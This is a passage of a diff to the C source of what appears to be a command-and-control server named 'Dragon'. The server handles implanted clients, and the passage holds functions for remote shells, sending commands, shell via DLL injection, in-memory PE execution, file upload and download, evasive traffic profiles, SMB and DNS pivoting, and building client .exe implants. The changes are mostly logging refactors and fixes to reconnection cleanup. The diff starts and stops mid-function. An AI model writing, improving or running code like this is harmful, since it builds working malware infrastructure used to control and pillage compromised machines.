             } else if (!strcmp(pack.opCode, "0x15")) {
                 if (decrypt_inner_payload_if_needed(&pack) != 0) continue;
@@ -1562,6 +1913,17 @@ void *handle_connection(void *args) {
                 printf("[DOWNLOAD] File saved: %s (%llu byte)\n",
                     xfer_client->xfer_dl_local,
                     (unsigned long long)xfer_client->xfer_dl_bytes);
+
+                {
+                    char *dl_id = xfer_client->id ? xfer_client->id : "unknown";
+                    char ev[768];
+                    snprintf(ev, sizeof(ev),
+                             "download_complete:%s:%s:%llu",
+                             dl_id, xfer_client->xfer_dl_local,
+                             (unsigned long long)xfer_client->xfer_dl_bytes);
+                    ctrl_push_event(ev);
+                }
+
                 xfer_client->xfer_dl_bytes = 0;
                 printf("\nDragon: ");
                 fflush(stdout);
@@ -1570,20 +1932,58 @@ void *handle_connection(void *args) {
         next_iter: ;
     }
     disconnected:
+    /* flush any pending response buffer before disconnect */
+    if (resp_buf && resp_used > 0) {
+        resp_buf[resp_used] = '\0';
+        char *src_id = (resp_target_id[0] != '\0')
+                       ? resp_target_id
+                       : (client->id ? client->id : "unknown");
+        size_t ev_len = 16 + ID_LEN + resp_used + 2;
+        char *ev = malloc(ev_len);
+        if (ev) {
+            snprintf(ev, ev_len, "command_output:%s:%s", src_id, resp_buf);
+            ctrl_push_event(ev);
+            free(ev);
+        }
+    }
+    free(resp_buf);
     while (client->in_shell) sleep(1);
 
+    /* push disconnect event before cleaning up */
+    if (client->id) {
+        char ev[256];
+        snprintf(ev, sizeof(ev), "session_lost:%s", client->id);
+        ctrl_push_event(ev);
+    }
+
     pthread_mutex_lock(&clients_collection_mutex);
+    /* mark the client itself as dead first */
+    client->status = "dead";
+    /* cascade: mark all sub-clients on this connection as dead and
+     * push session_lost events so the GUI updates */
     for (int i = 0; i < MAX_CLIENTS; ++i) {
         if (clients[i] && clients[i] != client
             && clients[i]->conn == client->conn) {
+            if (clients[i]->id) {
+                char child_ev[256];
+                snprintf(child_ev, sizeof(child_ev), "session_lost:%s",
+                         clients[i]->id);
+                ctrl_push_event(child_ev);
+            }
             registry_remove_all_for_client(i);
             clients[i]->status = "dead";
-            clients[i]->conn = NULL;  // previeni uso della connessione chiusa
+            clients[i]->conn = NULL;  /* prevent use of closed connection */
         }
     }
     pthread_mutex_unlock(&clients_collection_mutex);
 
-    client->trans->close(client->conn);
+    /* close connection (may already be NULL if listener_thread forced a reconnect) */
+    if (client->conn && client->trans)
+        client->trans->close(client->conn);
+    client->conn = NULL;
+
+    /* Remove client from clients[] array and do resource cleanup
+     * BEFORE releasing occupied, so add_client() won't double-free. */
     for (int i = 0; i < MAX_CLIENTS; i++) {
         if (clients[i] == client) {
             registry_remove_all_for_client(i);
@@ -1591,8 +1991,11 @@ void *handle_connection(void *args) {
         }
     }
     free_remote_listeners(client->remote_listeners);
-    if (client->xfer_dl_fp)
+    client->remote_listeners = NULL;
+    if (client->xfer_dl_fp) {
         fclose(client->xfer_dl_fp);
+        client->xfer_dl_fp = NULL;
+    }
 
     pthread_mutex_lock(&clients_collection_mutex);
     for (int i = 0; i < MAX_CLIENTS; ++i) {
@@ -1603,18 +2006,32 @@ void *handle_connection(void *args) {
     }
     pthread_mutex_unlock(&clients_collection_mutex);
 
+    /* Clear ls->client and release occupied so the listener can
+     * accept a reconnecting client. The old CLIENT is already out
+     * of clients[] so add_client() won't touch it. */
     pthread_mutex_lock(&list_mutex);
-    ListeningSocket *lsc = head_listeners;
-    while (lsc) {
-        if (lsc->client == client)
-            lsc->client = NULL;
-        lsc = lsc->next;
+    {
+        ListeningSocket *lsc = head_listeners;
+        while (lsc) {
+            if (lsc->client == client)
+                lsc->client = NULL;
+            lsc = lsc->next;
+        }
     }
     pthread_mutex_unlock(&list_mutex);
 
+    if (ls->thread_done) {
+        free(ls);
+    } else {
+        /* Only release occupied if we are still the current client.
+         * If listener_thread already did a reconnection handoff,
+         * ls->client is the NEW client — don't touch it. */
+        if (ls->client == client || ls->client == NULL)
+            ls->occupied = 0;
+    }
+
     free(client->id);
     free(client);
-    ls->occupied = 0;
     return NULL;
 }
 
@@ -1698,7 +2115,7 @@ void interactive_shell(int port, int level, const char *target_id) {
     pthread_mutex_unlock(&list_mutex);
 
     if (!ls) {
-        printf("[-] No active client on port %d\n", port);
+        cmd_printf("[-] No active client on port %d\n", port);
         return;
     }
     CLIENT *client = ls->client;
@@ -1715,7 +2132,7 @@ void interactive_shell(int port, int level, const char *target_id) {
     if (level > 1) {
         sub = return_client_by_id(target_id);
         if (!sub) {
-            printf("[ERROR] Sub-client %s not found\n", target_id);
+            cmd_printf("[ERROR] Sub-client %s not found\n", target_id);
             client->in_shell = 0;
             return;
         }
@@ -1727,7 +2144,7 @@ void interactive_shell(int port, int level, const char *target_id) {
                                     (uint8_t*)start.payload, 0,
                                     (uint8_t*)start.payload,
                                     &blob_len) != 0) {
-            printf("[ERROR] Encrypt 0x03 failed\n");
+            cmd_printf("[ERROR] Encrypt 0x03 failed\n");
             client->in_shell = 0;
             return;
         }
@@ -1845,14 +2262,14 @@ void send_dll_to_client(int port, int pid, const char *dll_path,
         ls = ls->next;
     pthread_mutex_unlock(&list_mutex);
 
-    if (!ls) { printf("[-] No active client on port %d\n", port); return; }
+    if (!ls) { cmd_printf("[-] No active client on port %d\n", port); return; }
     CLIENT *nexthop   = ls->client;
     const char *target_id = nexthop->id;
     CLIENT *dst = NULL;
     if (level > 1) {
         dst = return_client_by_id(target_id);
         if (!dst) {
-            printf("[ERROR] Target not found: %s\n", target_id); return;
+            cmd_printf("[ERROR] Target not found: %s\n", target_id); return;
         }
     }
 
@@ -1872,7 +2289,7 @@ void send_dll_to_client(int port, int pid, const char *dll_path,
                                     pkt.payload_size,
                                     (uint8_t*)pkt.payload,
                                     &blob_len) != 0) {
-            printf("[ERROR] Encrypt 0x07 failed\n"); return;
+            cmd_printf("[ERROR] Encrypt 0x07 failed\n"); return;
         }
         pkt.payload_size = blob_len;
     }
@@ -1883,7 +2300,7 @@ void send_dll_to_client(int port, int pid, const char *dll_path,
     }
 
     FILE *f = fopen(dll_path, "rb");
-    if (!f) { printf("[-] DLL not found: %s\n", dll_path); return; }
+    if (!f) { cmd_printf("[-] DLL not found: %s\n", dll_path); return; }
     fseek(f, 0, SEEK_END);
     size_t dll_size = ftell(f);
     rewind(f);
@@ -1935,7 +2352,7 @@ void send_dll_to_client(int port, int pid, const char *dll_path,
         sent += chunk;
     }
     free(dll_buf);
-    printf("[DLL] Sent '%s' to client (PID %d)\n", dll_path, pid);
+    cmd_printf("[DLL] Sent '%s' to client (PID %d)\n", dll_path, pid);
 }
 
 /* =========================================================================
@@ -1956,9 +2373,19 @@ void *listener_thread(void *arg) {
             continue;
         }
         if (ls->occupied) {
-            printf("Port %d already occupied, rejecting\n", ls->port);
-            ls->trans->close(conn);
-            continue;
+            /* Reconnection: force-close the old client so its
+             * handle_connection thread reaches disconnected: and
+             * cleans up asynchronously. Accept the new connection. */
+            printf("Port %d: reconnection — closing old session\n", ls->port);
+            CLIENT *old = ls->client;
+            if (old) {
+                if (old->conn && old->trans)
+                    old->trans->close(old->conn);
+                old->conn   = NULL;   /* prevent double-close in cleanup */
+                old->status = "dead";
+            }
+            ls->client   = NULL;
+            ls->occupied = 0;
         }
         ls->occupied = 1;
         printf("Port %d accepted %s:%d\n", ls->port,
@@ -1986,6 +2413,10 @@ void *listener_thread(void *arg) {
         new_client->id         = NULL;
         strncpy(new_client->listener_name, ls->name, sizeof(new_client->listener_name) - 1);
         new_client->listener_name[sizeof(new_client->listener_name) - 1] = '\0';
+        new_client->listener_port = ls->port;
+        /* L1: real transport = listener transport */
+        snprintf(new_client->real_transport, sizeof(new_client->real_transport),
+                 "%s", ls->trans->name ? ls->trans->name : "N/A");
         new_client->shell_pkt_ready = 0;
         pthread_mutex_init(&new_client->shell_pkt_mu, NULL);
         pthread_cond_init(&new_client->shell_pkt_cond, NULL);
@@ -2019,6 +2450,13 @@ void *listener_thread(void *arg) {
         pthread_detach(handler_thread);
     }
     printf("Listener thread port %d exiting\n", ls->port);
+    if (ls->occupied) {
+        /* handle_connection is still running with a reference to ls.
+           Mark thread as done; handle_connection will free ls on exit. */
+        ls->thread_done = 1;
+    } else {
+        free(ls);
+    }
     return NULL;
 }
 
@@ -2053,17 +2491,17 @@ static void profile_set_defaults(malleable_profile_t *p)
  * ====================================================================== */
 int start_listen_on_port(const char *name, const char *proto, int port, const malleable_profile_t *prof) {
     if (registry_name_exists(name)) {
-        printf("[!] Listener name \"%s\" already exists\n", name);
+        cmd_printf("[!] Listener name \"%s\" already exists\n", name);
         return -1;
     }
     transport_t *trans = transport_get(proto);
     if (!trans) {
-        fprintf(stderr, "Unknown transport: %s\n", proto);
+        cmd_printf("Unknown transport: %s\n", proto);
         return -1;
     }
     int handle = trans->listen(port);
     if (handle < 0) {
-        fprintf(stderr, "[%s] listen failed on port %d\n",
+        cmd_printf("[%s] listen failed on port %d\n",
                 trans->name, port);
         return -1;
     }
@@ -2077,10 +2515,11 @@ int start_listen_on_port(const char *name, const char *proto, int port, const ma
     ls->handle   = handle;
     ls->port     = port;
     snprintf(ls->name, sizeof(ls->name), "%s", name);
-    ls->active   = 1;
-    ls->occupied = 0;
-    ls->next     = NULL;
-    ls->client   = NULL;
+    ls->active      = 1;
+    ls->occupied    = 0;
+    ls->thread_done = 0;
+    ls->next        = NULL;
+    ls->client      = NULL;
 
     if (prof)
         memcpy(&ls->profile, prof, sizeof ls->profile);
@@ -2100,8 +2539,8 @@ int start_listen_on_port(const char *name, const char *proto, int port, const ma
     head_listeners = ls;
     pthread_mutex_unlock(&list_mutex);
 
-    printf("Started listening on port %d using %s\n", port, trans->name);
-    registry_add_listener(name, port, proto, -1, prof);
+    cmd_printf("Started listening on port %d using %s\n", port, trans->name);
+    registry_add_listener(name, port, proto, -1, NULL, prof);
     return 0;
 }
 
@@ -2118,11 +2557,13 @@ int stop_listen_on_port(const char *name) {
         ListeningSocket *ls = *curr;
         if (strcmp(ls->name, name) == 0) {
             ls->active = 0;
+            int stopped_port = ls->port;
             if (ls->trans && ls->trans->close_listener)
                 ls->trans->close_listener(ls->handle);
             *curr = ls->next;
-            free(ls);
-            printf("Stopped listener \"%s\" (port %d)\n", ls->name, ls->port);
+            cmd_printf("Stopped listener \"%s\" (port %d)\n", name, stopped_port);
+            /* do NOT free(ls) here: the detached listener_thread still
+               references it. The thread frees ls when it exits. */
             pthread_mutex_unlock(&list_mutex);
             registry_remove_listener(name);
             return 0;
@@ -2130,7 +2571,7 @@ int stop_listen_on_port(const char *name) {
         curr = &(*curr)->next;
     }
     pthread_mutex_unlock(&list_mutex);
-    printf("No listener named \"%s\"\n", name);
+    cmd_printf("No listener named \"%s\"\n", name);
     return -1;
 }
 
@@ -2142,9 +2583,9 @@ int stop_listen_on_port(const char *name) {
 void list_listeners() {
     pthread_mutex_lock(&list_mutex);
     ListeningSocket *curr = head_listeners;
-    if (!curr) { printf("No active listeners.\n"); }
+    if (!curr) { cmd_printf("No active listeners.\n"); }
     while (curr) {
-        printf("Port %d [%s] occupied: %s\n",
+        cmd_printf("Port %d [%s] occupied: %s\n",
                curr->port,
                curr->trans ? curr->trans->name : "?",
                curr->occupied ? "YES" : "NO");
@@ -2179,7 +2620,7 @@ void send_command_to_client(int port, int level,
             if (level > 1) {
                 dst = return_client_by_id(target_id);
                 if (!dst) {
-                    printf("[ERROR] Unknown route to %s\n", target_id);
+                    cmd_printf("[ERROR] Unknown route to %s\n", target_id);
                     pthread_mutex_unlock(&list_mutex);
                     return;
                 }
@@ -2207,7 +2648,7 @@ void send_command_to_client(int port, int level,
                                             packet.payload_size,
                                             (uint8_t*)packet.payload,
                                             &blob_len) != 0) {
-                    printf("[ERROR] Payload encryption failed\n");
+                    cmd_printf("[ERROR] Payload encryption failed\n");
                     pthread_mutex_unlock(&list_mutex);
                     return;
                 }
@@ -2216,10 +2657,10 @@ void send_command_to_client(int port, int level,
             if (send_packet(nexthop->conn, nexthop->trans,
                              nexthop->key_tx, nexthop->iv_tx, &nexthop->tx_ctr, nexthop->ck_tx,
                              &nexthop->tx_epoch, &packet) == 0)
-                printf("[COMMAND] Sent to %s (level %d)\n",
+                cmd_printf("[COMMAND] Sent to %s (level %d)\n",
                        target_id, level);
             else
-                printf("[COMMAND] Failed to send to %s\n", target_id);
+                cmd_printf("[COMMAND] Failed to send to %s\n", target_id);
             break;
         }
         curr = curr->next;
@@ -2239,7 +2680,7 @@ void send_start_listener_to_client(int port, int level,
                                     const char *transport_type,
                                     const char *listener_name) {
     if (registry_name_exists(listener_name)) {
-        printf("[!] Listener name \"%s\" already exists\n", listener_name);
+        cmd_printf("[!] Listener name \"%s\" already exists\n", listener_name);
         return;
     }
     pthread_mutex_lock(&list_mutex);
@@ -2279,9 +2720,9 @@ void send_start_listener_to_client(int port, int level,
                 pkt.payload_size = blob_len;
             }
             if (send_packet(nexthop->conn, nexthop->trans, nexthop->key_tx, nexthop->iv_tx, &nexthop->tx_ctr, nexthop->ck_tx, &nexthop->tx_epoch, &pkt) == 0) {
-                printf("[INFO] 0x0B sent -> %s (name=%s), waiting for ACK\n", target_id, listener_name);
+                cmd_printf("[INFO] 0x0B sent -> %s (name=%s), waiting for ACK\n", target_id, listener_name);
             } else
-                printf("[ERROR] Failed start listener -> %s\n", target_id);
+                cmd_printf("[ERROR] Failed start listener -> %s\n", target_id);
             break;
         }
         curr = curr->next;
@@ -2332,7 +2773,7 @@ void send_stop_listener_to_client(int port, int level,
                 pkt.payload_size = blob_len;
             }
             if (send_packet(nexthop->conn, nexthop->trans, nexthop->key_tx, nexthop->iv_tx, &nexthop->tx_ctr, nexthop->ck_tx, &nexthop->tx_epoch, &pkt) == 0) {
-                printf("[INFO] Stop listener \"%s\" -> %s\n",
+                cmd_printf("[INFO] Stop listener \"%s\" -> %s\n",
                        listener_name, target_id);
                 CLIENT *target = (level > 1 && dst) ? dst : nexthop;
                 RemoteListener **pp = &target->remote_listeners;
@@ -2347,7 +2788,7 @@ void send_stop_listener_to_client(int port, int level,
                 }
                 registry_remove_listener(listener_name);
             } else
-                printf("[ERROR] Failed stop listener -> %s\n", target_id);
+                cmd_printf("[ERROR] Failed stop listener -> %s\n", target_id);
             break;
         }
         curr = curr->next;
@@ -2364,8 +2805,13 @@ void send_stop_listener_to_client(int port, int level,
  * Returns 0 on success, -1 on failure.
  * ====================================================================== */
 static int file_send_packet(CLIENT *nexthop, CLIENT *dst, int level, const char *target_id, const char *opcode, const void *payload_data, size_t payload_len) {
+    if (!nexthop || !nexthop->conn || !nexthop->trans) {
+        fprintf(stderr, "[file_send_packet] NULL nexthop/conn/trans for %s\n",
+                target_id ? target_id : "?");
+        return -1;
+    }
     PACKET_DRAGON p = {0};
-    strcpy(p.opCode, opcode);
+    strncpy(p.opCode, opcode, 5);
     p.target_level = level;
     strncpy(p.target_id, target_id, ID_LEN - 1);
     size_t max_clear = (level > 1 && dst)
@@ -2405,7 +2851,7 @@ void send_file_to_client(int port, int level, const char *target_id, const char 
     }
     pthread_mutex_unlock(&list_mutex);
     if(!ls) {
-        printf("[-] No client found on port %d\n", port);
+        cmd_printf("[-] No client found on port %d\n", port);
         return;
     }
     CLIENT *nexthop = ls->client;
@@ -2413,11 +2859,11 @@ void send_file_to_client(int port, int level, const char *target_id, const char 
     if(level > 1) {
         dst = return_client_by_id(target_id);
         if(!dst) {
-            printf("[-] No client %s found\n", target_id);
+            cmd_printf("[-] No client %s found\n", target_id);
             return;
         }
     }
-    printf("localpath %s\n", local_path);
+    cmd_printf("localpath %s\n", local_path);
     FILE *fp = fopen(local_path, "rb");
     if(!fp) {
         perror("[ERROR] fopen");
@@ -2435,10 +2881,10 @@ void send_file_to_client(int port, int level, const char *target_id, const char 
     memcpy(start_payload + 8, remote_path, pathlen);
 
     if(file_send_packet(nexthop, dst, level, target_id, "0x17", start_payload, 8 + pathlen) != 0) {
-        printf("[ERROR] Send START failed\n");
+        cmd_printf("[ERROR] Send START failed\n");
         goto done;
     } 
-    printf("[UPLOAD] Start: %s -> %s (%llu byte)\n", local_path, remote_path, (unsigned long long)total_size);
+    cmd_printf("[UPLOAD] Start: %s -> %s (%llu byte)\n", local_path, remote_path, (unsigned long long)total_size);
     /* 0x18: CHUNK × N */
     uint8_t  chunk_buf[4 + FILE_CHUNK_SIZE];
     uint32_t chunk_idx = 0;
@@ -2449,7 +2895,7 @@ void send_file_to_client(int port, int level, const char *target_id, const char 
         memcpy(chunk_buf, &idx_le, 4);
         if (file_send_packet(nexthop, dst, level, target_id,
                                 "0x18", chunk_buf, 4 + n) != 0) {
-            printf("[ERROR] Send chunk %u failed\n", chunk_idx);
+            cmd_printf("[ERROR] Send chunk %u failed\n", chunk_idx);
             goto done;
         }
         chunk_idx++;
@@ -2457,10 +2903,10 @@ void send_file_to_client(int port, int level, const char *target_id, const char 
 
     /* 0x19: END */
     if (file_send_packet(nexthop, dst, level, target_id, "0x19", &total_size, 8) != 0) {
-        printf("[ERROR] Send END failed\n");
+        cmd_printf("[ERROR] Send END failed\n");
         goto done;
     }
-    printf("[UPLOAD] Complete: %llu byte sent\n", (unsigned long long)total_size);
+    cmd_printf("[UPLOAD] Complete: %llu byte sent\n", (unsigned long long)total_size);
 
 done:
     fclose(fp);
@@ -2481,7 +2927,7 @@ void send_file_download_request(int port, int level, const char *target_id, cons
     }
     pthread_mutex_unlock(&list_mutex);
     if(!ls) {
-        printf("[-] No client found on port %d\n", port);
+        cmd_printf("[-] No client found on port %d\n", port);
         return;
     }
     CLIENT *nexthop = ls->client;
@@ -2489,13 +2935,13 @@ void send_file_download_request(int port, int level, const char *target_id, cons
     if(level > 1) {
         dst = return_client_by_id(target_id);
         if(!dst) {
-            printf("[-] No client %s found\n", target_id);
+            cmd_printf("[-] No client %s found\n", target_id);
             return;
         }
     }
     CLIENT *target = (level > 1) ? dst : nexthop;
     if (target->xfer_dl_active) {
-        printf("[ERROR] Download in progress for this client\n");
+        cmd_printf("[ERROR] Download in progress for this client\n");
         return;
     }
     target->xfer_dl_fp = fopen(local_path, "wb");
@@ -2523,7 +2969,7 @@ void send_file_download_request(int port, int level, const char *target_id, cons
         uint8_t tmp_dl[PLAINTEXT_SIZE];
         memcpy(tmp_dl, pkt.payload, pkt.payload_size);
         if (dragon_encryption_blob(dst->key_tx, dst->iv_tx, &dst->tx_ctr, tmp_dl, pkt.payload_size, (uint8_t*)pkt.payload, &bl) != 0) {
-            printf("[ERROR] Encrypt 0x14 start download failed\n");
+            cmd_printf("[ERROR] Encrypt 0x14 start download failed\n");
             fclose(target->xfer_dl_fp);
             target->xfer_dl_fp = NULL;
             target->xfer_dl_active = 0;
@@ -2534,9 +2980,9 @@ void send_file_download_request(int port, int level, const char *target_id, cons
     if (send_packet(nexthop->conn, nexthop->trans,
                              nexthop->key_tx, nexthop->iv_tx, &nexthop->tx_ctr, nexthop->ck_tx,
                              &nexthop->tx_epoch, &pkt) == 0) {
-        printf("[DOWNLOAD] Request sent: %s -> %s\n", remote_path, local_path);
+        cmd_printf("[DOWNLOAD] Request sent: %s -> %s\n", remote_path, local_path);
     } else {
-        printf("[ERROR] Sending download request 0x14 failed\n");
+        cmd_printf("[ERROR] Sending download request 0x14 failed\n");
         fclose(target->xfer_dl_fp);
         target->xfer_dl_fp = NULL;
         target->xfer_dl_active = 0;
@@ -2562,7 +3008,7 @@ void send_exec_memory(int port, int level, const char *target_id,
     pthread_mutex_unlock(&list_mutex);
  
     if (!ls) {
-        printf("[-] No client on port %d\n", port);
+        cmd_printf("[-] No client on port %d\n", port);
         return;
     }
  
@@ -2571,7 +3017,7 @@ void send_exec_memory(int port, int level, const char *target_id,
     if (level > 1) {
         dst = return_client_by_id(target_id);
         if (!dst) {
-            printf("[ERROR] Client %s not found\n", target_id);
+            cmd_printf("[ERROR] Client %s not found\n", target_id);
             return;
         }
     }
@@ -2585,7 +3031,7 @@ void send_exec_memory(int port, int level, const char *target_id,
     uint64_t total_size = (uint64_t)ftell(fp);
     rewind(fp);
  
-    printf("[EXEC] File: %s (%llu byte)\n",
+    cmd_printf("[EXEC] File: %s (%llu byte)\n",
            local_path, (unsigned long long)total_size);
  
     /* -- 0x1B: START [1 byte reserved][8 byte PE size] -- */
@@ -2595,11 +3041,11 @@ void send_exec_memory(int port, int level, const char *target_id,
  
     if (file_send_packet(nexthop, dst, level, target_id,
                           "0x1B", start, sizeof start) != 0) {
-        printf("[ERROR] Invio 0x1B failed\n");
+        cmd_printf("[ERROR] Invio 0x1B failed\n");
         fclose(fp);
         return;
     }
-    printf("[EXEC] 0x1B START sent\n");
+    cmd_printf("[EXEC] 0x1B START sent\n");
  
     if (args && strlen(args) > 0) {
         const char *ap  = args;
@@ -2609,7 +3055,7 @@ void send_exec_memory(int port, int level, const char *target_id,
             size_t chunk = rem > FILE_CHUNK_SIZE ? FILE_CHUNK_SIZE : rem;
             if (file_send_packet(nexthop, dst, level, target_id,
                                   "0x1D", ap, chunk) != 0) {
-                printf("[ERROR] Sending args chunk failed\n");
+                cmd_printf("[ERROR] Sending args chunk failed\n");
                 fclose(fp);
                 return;
             }
@@ -2618,11 +3064,11 @@ void send_exec_memory(int port, int level, const char *target_id,
         }
         if (file_send_packet(nexthop, dst, level, target_id,
                               "0x1D", "", 0) != 0) {
-            printf("[ERROR] Sending args terminator failed\n");
+            cmd_printf("[ERROR] Sending args terminator failed\n");
             fclose(fp);
             return;
         }
-        printf("[EXEC] 0x1D ARGS sent (%zu byte)\n", strlen(args));
+        cmd_printf("[EXEC] 0x1D ARGS sent (%zu byte)\n", strlen(args));
     }
  
     /* -- C: CHUNK × N -- */
@@ -2636,14 +3082,14 @@ void send_exec_memory(int port, int level, const char *target_id,
  
         if (file_send_packet(nexthop, dst, level, target_id,
                               "0x1C", chunk_buf, 4 + n) != 0) {
-            printf("[ERROR] Chunk %u failed\n", chunk_idx);
+            cmd_printf("[ERROR] Chunk %u failed\n", chunk_idx);
             break;
         }
         chunk_idx++;
     }
  
     fclose(fp);
-    printf("[EXEC] PE sent (%u chunk) -> execution started into the client\n",
+    cmd_printf("[EXEC] PE sent (%u chunk) -> execution started into the client\n",
            chunk_idx);
 }
 
@@ -2753,13 +3199,13 @@ static int profile_load_from_file(const char *path, malleable_profile_t *p)
         else if (strcmp(key, "pkt_pad_max") == 0)
             p->pkt_pad_max = (uint16_t)atoi(val);
         else
-            printf("[PROFILE] unknown key: '%s'\n", key);
+            cmd_printf("[PROFILE] unknown key: '%s'\n", key);
 
         count++;
     }
 
     fclose(f);
-    printf("[PROFILE] loaded %d settings from %s\n", count, path);
+    cmd_printf("[PROFILE] loaded %d settings from %s\n", count, path);
     return 0;
 }
 
@@ -2768,7 +3214,7 @@ static void profile_reload(void)
     if (profile_load_from_file(PROFILE_CONF_PATH, &g_profile) == 0)
         g_profile_loaded = 1;
     else
-        printf("[PROFILE] %s not found, using defaults\n", PROFILE_CONF_PATH);
+        cmd_printf("[PROFILE] %s not found, using defaults\n", PROFILE_CONF_PATH);
 }
 
 static int profile_save_default(const char *path)
@@ -2783,7 +3229,7 @@ static int profile_save_default(const char *path)
     if (fd < 0) return -1;
     f = fdopen(fd, "w");
     if (!f) {
-        printf("[PROFILE] cannot create %s\n", path);
+        cmd_printf("[PROFILE] cannot create %s\n", path);
         return -1;
     }
 
@@ -2817,7 +3263,7 @@ static int profile_save_default(const char *path)
     );
 
     fclose(f);
-    printf("[PROFILE] created default %s\n", path);
+    cmd_printf("[PROFILE] created default %s\n", path);
     return 0;
 }
 
@@ -2840,7 +3286,7 @@ static void generate_client(const char *transport, int level, const char *host, 
                             const malleable_profile_t *profile) {
     FILE *f = fopen("server_pub.h", "r");
     if (!f) {
-        printf("[ERROR] server_pub.h not found - run keygen first\n");
+        cmd_printf("[ERROR] server_pub.h not found - run keygen first\n");
         return;
     }
     fclose(f);
@@ -2848,7 +3294,7 @@ static void generate_client(const char *transport, int level, const char *host, 
     char cp_cmd[512];
     snprintf(cp_cmd, sizeof cp_cmd, "cp server_pub.h %s/", CLIENT_SRC_DIR);
     if (system(cp_cmd) != 0) {
-        printf("[ERROR] Failed to copy server_pub.h to %s/\n", CLIENT_SRC_DIR);
+        cmd_printf("[ERROR] Failed to copy server_pub.h to %s/\n", CLIENT_SRC_DIR);
         return;
     }
 
@@ -2856,7 +3302,7 @@ static void generate_client(const char *transport, int level, const char *host, 
 
     char cwd[512];
     if (!getcwd(cwd, sizeof cwd)) {
-        printf("[ERROR] Cannot get working directory\n");
+        cmd_printf("[ERROR] Cannot get working directory\n");
         return;
     }
 
@@ -2904,41 +3350,51 @@ static void generate_client(const char *transport, int level, const char *host, 
         OUTPUT_DIR);
 
     if (strcmp(transport, "dns") == 0)
-        printf("[GENERATE] Building client (level=%d, %s, domain=%s, resolver=%s:%d, beacon=%ds)\n",
-            level, transport, profile->dns_domain, host, port, profile->beacon_interval_s);
+        cmd_printf("[GENERATE] Building client (level=%d, %s, domain=%s, resolver=%s:%d, beacon=%ds)\n",
+            level, transport, profile->dns_domain,
+            (level == 1) ? host : father_ip,
+            (level == 1) ? port : father_port,
+            profile->beacon_interval_s);
     else
-        printf("[GENERATE] Building client (level=%d, %s, %s:%d, beacon=%ds)\n",
-            level, transport, host, port, profile->beacon_interval_s);
+        cmd_printf("[GENERATE] Building client (level=%d, %s, %s:%d, beacon=%ds)\n",
+            level, transport,
+            (level == 1) ? host : father_ip,
+            (level == 1) ? port : father_port,
+            profile->beacon_interval_s);
     fflush(stdout);
 
     FILE *proc = popen(cmd, "r");
     if (!proc) {
-        printf("[ERROR] Failed to run cmake\n");
+        cmd_printf("[ERROR] Failed to run cmake\n");
         return;
     }
 
     char line[512];
     while (fgets(line, sizeof line, proc))
-        printf("  %s", line);
+        cmd_printf("  %s", line);
 
     int status = pclose(proc);
     if (status == 0) {
         char final_name[512];
+        /* use the IP the client will actually connect to in the filename:
+           L1 connects to host (server), L2+ connects to father_ip */
+        const char *name_ip = (level == 1) ? host : father_ip;
+        int name_port = (level == 1) ? port : father_port;
         if (strcmp(transport, "smb") == 0)
             snprintf(final_name, sizeof final_name,
                      "%s/client_L%d_%s_%s_%s.exe",
-                     OUTPUT_DIR, level, transport, host, profile->smb_pipe_name);
+                     OUTPUT_DIR, level, transport, name_ip, profile->smb_pipe_name);
         else
             snprintf(final_name, sizeof final_name,
                      "%s/client_L%d_%s_%s_%d.exe",
-                     OUTPUT_DIR, level, transport, host, port);
+                     OUTPUT_DIR, level, transport, name_ip, name_port);
         char mv_cmd[1024];
         snprintf(mv_cmd, sizeof mv_cmd,
                  "cp %s/build/client.exe %s", OUTPUT_DIR, final_name);
         system(mv_cmd);
-        printf("[GENERATE] Success: %s\n", final_name);
+        cmd_printf("[GENERATE] Success: %s\n", final_name);
     } else {
-        printf("[GENERATE] Failed (exit %d)\n", status);
+        cmd_printf("[GENERATE] Failed (exit %d)\n", status);
     }
 }
 
@@ -2948,39 +3404,923 @@ static void generate_client(const char *transport, int level, const char *host, 
  * Prints all available commands with usage.
  * ====================================================================== */
 void print_help_commands() {
-    printf("Commands:\n");
-    printf("  start <name> <proto> <port>           - Start listener\n");
-    printf("  stop <name>                           - Stop listener\n");
-    printf("  list                                  - List active listeners\n");
-    printf("  listeners                             - List all active listeners\n");
-    printf("  clients                               - List connected clients\n");
-    printf("  send <port> <level> <id> <cmd>        - Send command\n");
-    printf("  shell <port> <level> <id>             - Interactive shell\n");
-    printf("  shell_dll <port> <pid> <dll> <level>  - Shell via DLL injection\n");
-    printf("  stlistener <port> <level> <id> <name> <lport> <proto>  - Start client listener\n");
-    printf("  stlistener <port> <level> <id> <name> smb              - Start SMB listener\n");
-    printf("  stop_listener <port> <level> <id> <name>               - Stop client listener\n");
-    printf("  listlisteners <port> <level> <id>     - List client listeners\n");
-    printf("  listroutes <port> <level> <id>        - List client routes\n");
-    printf("  uploads <port> <level> <id> <local_file_path> <remote_file_path> - Uploads file to client\n");
-    printf("  downloads <port> <level> <id> <remote_file_path> <local_file_path> - Downloads file to client\n");
-    printf("  execmem <port> <level> <id> <path> [args] - Exec PE in memory\n");
-    printf("  generate <transport> <level> <ip> <port> <name_listener> - Build client\n");
-    printf("  generate smb <level> <father_ip> <father_id> <name_listener> - Build SMB client (multi-level only)\n");
-    printf("  profile_reload                        - Get current profile from %s\n", PROFILE_CONF_PATH);
-    printf("  profile                               - Show current profile from memory\n");
-    printf("  profile_init                          - Create default %s\n", PROFILE_CONF_PATH);
-    printf("  exit                                  - Exit\n");
-    printf("  help                                  - This help\n");
+    cmd_printf("Commands:\n");
+    cmd_printf("  start <name> <proto> <port>           - Start listener\n");
+    cmd_printf("  stop <name>                           - Stop listener\n");
+    cmd_printf("  list                                  - List active listeners\n");
+    cmd_printf("  listeners                             - List all active listeners\n");
+    cmd_printf("  clients                               - List connected clients\n");
+    cmd_printf("  send <port> <level> <id> <cmd>        - Send command\n");
+    cmd_printf("  shell <port> <level> <id>             - Interactive shell\n");
+    cmd_printf("  shell_dll <port> <pid> <dll> <level>  - Shell via DLL injection\n");
+    cmd_printf("  stlistener <port> <level> <id> <name> <lport> <proto>  - Start client listener\n");
+    cmd_printf("  stlistener <port> <level> <id> <name> smb              - Start SMB listener\n");
+    cmd_printf("  stop_listener <port> <level> <id> <name>               - Stop client listener\n");
+    cmd_printf("  listlisteners <port> <level> <id>     - List client listeners\n");
+    cmd_printf("  listroutes <port> <level> <id>        - List client routes\n");
+    cmd_printf("  uploads <port> <level> <id> <local_file_path> <remote_file_path> - Uploads file to client\n");
+    cmd_printf("  downloads <port> <level> <id> <remote_file_path> <local_file_path> - Downloads file to client\n");
+    cmd_printf("  execmem <port> <level> <id> <path> [args] - Exec PE in memory\n");
